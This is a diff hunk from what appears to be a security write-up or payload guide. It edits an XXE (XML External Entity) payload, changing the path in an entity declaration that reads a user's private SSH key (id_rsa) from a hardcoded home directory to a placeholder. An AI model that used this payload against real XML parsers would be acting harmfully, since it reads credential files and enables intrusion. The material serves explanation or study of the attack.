@@ -412,7 +412,7 @@ Payload:
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
-<!DOCTYPE foo [<!ENTITY example SYSTEM "/home/barry/.ssh/id_rsa">]>
+<!DOCTYPE foo [<!ENTITY example SYSTEM "<WORKDIR>/.ssh/id_rsa">]>
 <comment>
   <name>Joe</name>
   <author>Barry</author>
